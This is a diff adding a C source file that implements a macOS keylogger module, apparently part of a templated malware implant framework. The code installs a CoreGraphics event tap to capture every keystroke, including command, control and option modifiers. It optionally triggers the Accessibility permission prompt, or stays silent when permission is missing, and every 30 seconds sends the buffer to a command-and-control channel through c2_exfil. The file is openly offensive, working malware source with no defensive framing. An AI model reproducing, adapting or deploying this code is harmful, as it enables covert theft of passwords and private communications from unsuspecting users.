@@ -1,0 +1,154 @@
+#include "mod_keylogger.h"
+#include "c2_exfil.h"
+
+#include <stdio.h>
+#include <stdlib.h>
+#include <string.h>
+#include <unistd.h>
+#include <pthread.h>
+#include <time.h>
+#include <CoreFoundation/CoreFoundation.h>
+#include <ApplicationServices/ApplicationServices.h>
+
+#define KLOG_BUF_SZ 65536
+#define KLOG_FLUSH_INTERVAL 30  /* seconds */
+
+static char       _klog_buf[KLOG_BUF_SZ];
+static int        _klog_pos      = 0;
+static int        _klog_running  = 0;
+static pthread_t  _klog_thread;
+static pthread_mutex_t _klog_mtx = PTHREAD_MUTEX_INITIALIZER;
+static time_t     _klog_last_flush = 0;
+
+static CFMachPortRef _klog_tap = NULL;
+static CFRunLoopRef  _klog_rl  = NULL;
+
+static void _klog_append(const char *s) {
+    pthread_mutex_lock(&_klog_mtx);
+    int len = (int)strlen(s);
+    if (_klog_pos + len < KLOG_BUF_SZ - 1) {
+        memcpy(_klog_buf + _klog_pos, s, len);
+        _klog_pos += len;
+    }
+    pthread_mutex_unlock(&_klog_mtx);
+}
+
+static CGEventRef _klog_callback(CGEventTapProxy proxy, CGEventType type,
+                                  CGEventRef event, void *refcon) {
+    (void)proxy; (void)refcon;
+    if (type == kCGEventKeyDown) {
+        UniCharCount len = 0;
+        UniChar chars[4] = {0};
+        CGEventKeyboardGetUnicodeString(event, 4, &len, chars);
+        if (len > 0) {
+            char utf8[16] = {0};
+            /* simple BMP → UTF-8 */
+            if (chars[0] < 0x80) {
+                utf8[0] = (char)chars[0];
+            } else if (chars[0] < 0x800) {
+                utf8[0] = (char)(0xC0 | (chars[0] >> 6));
+                utf8[1] = (char)(0x80 | (chars[0] & 0x3F));
+            } else {
+                utf8[0] = (char)(0xE0 | (chars[0] >> 12));
+                utf8[1] = (char)(0x80 | ((chars[0] >> 6) & 0x3F));
+                utf8[2] = (char)(0x80 | (chars[0] & 0x3F));
+            }
+            /* modifier labels */
+            CGEventFlags flags = CGEventGetFlags(event);
+            if (flags & kCGEventFlagMaskCommand)  _klog_append("[CMD]");
+            if (flags & kCGEventFlagMaskControl)  _klog_append("[CTL]");
+            if (flags & kCGEventFlagMaskAlternate) _klog_append("[OPT]");
+            if (chars[0] == '\r' || chars[0] == '\n') {
+                _klog_append("[RET]\n");
+            } else if (chars[0] == 0x7F) {
+                _klog_append("[BS]");
+            } else if (chars[0] < 0x20) {
+                char esc[8]; snprintf(esc, sizeof(esc), "[%02X]", chars[0]);
+                _klog_append(esc);
+            } else {
+                _klog_append(utf8);
+            }
+        }
+    }
+    return event;
+}
+
+static void *_klog_run(void *arg) {
+    (void)arg;
+
+{% if keylogger_prompt %}
+    /* Trigger the Accessibility permission dialog */
+    CFStringRef k = CFSTR("AXTrustedCheckOptionPrompt");
+    CFBooleanRef v = kCFBooleanTrue;
+    CFDictionaryRef opts = CFDictionaryCreate(NULL,
+        (const void **)&k, (const void **)&v, 1,
+        &kCFTypeDictionaryKeyCallBacks, &kCFTypeDictionaryValueCallBacks);
+    AXIsProcessTrustedWithOptions(opts);
+    CFRelease(opts);
+    /* Brief pause for the user to grant permission */
+    sleep(5);
+{% else %}
+    /* Silent check — skip if not granted */
+    if (!AXIsProcessTrusted()) return NULL;
+{% endif %}
+
+    _klog_tap = CGEventTapCreate(
+        kCGSessionEventTap,
+        kCGHeadInsertEventTap,
+        kCGEventTapOptionListenOnly,
+        CGEventMaskBit(kCGEventKeyDown),
+        _klog_callback,
+        NULL
+    );
+    if (!_klog_tap) return NULL;
+
+    CFRunLoopSourceRef src = CFMachPortCreateRunLoopSource(NULL, _klog_tap, 0);
+    _klog_rl = CFRunLoopGetCurrent();
+    CFRunLoopAddSource(_klog_rl, src, kCFRunLoopCommonModes);
+    CGEventTapEnable(_klog_tap, true);
+    CFRelease(src);
+
+    _klog_last_flush = time(NULL);
+    while (_klog_running) {
+        CFRunLoopRunInMode(kCFRunLoopDefaultMode, 1.0, false);
+
+        time_t now = time(NULL);
+        if (now - _klog_last_flush >= KLOG_FLUSH_INTERVAL && _klog_pos > 0) {
+            mod_keylogger_flush();
+            _klog_last_flush = now;
+        }
+    }
+
+    CGEventTapEnable(_klog_tap, false);
+    CFRelease(_klog_tap);
+    _klog_tap = NULL;
+    return NULL;
+}
+
+int mod_keylogger_init(void)    { return 0; }
+void mod_keylogger_cleanup(void) { mod_keylogger_flush(); }
+
+int mod_keylogger_tick(const char *host, int port) {
+    (void)host; (void)port;
+    time_t now = time(NULL);
+    if (_klog_running && now - _klog_last_flush >= KLOG_FLUSH_INTERVAL && _klog_pos > 0) {
+        mod_keylogger_flush();
+        _klog_last_flush = now;
+    }
+    return 0;
+}
+
+void mod_keylogger_flush(void) {
+    pthread_mutex_lock(&_klog_mtx);
+    if (_klog_pos > 0) {
+        c2_exfil("KEYLOG", _klog_buf, _klog_pos);
+        _klog_pos = 0;
+    }
+    pthread_mutex_unlock(&_klog_mtx);
+}
+
+void mod_keylogger_trigger(void) {
+    if (_klog_running) return;
+    _klog_running = 1;
+    pthread_create(&_klog_thread, NULL, _klog_run, NULL);
+}
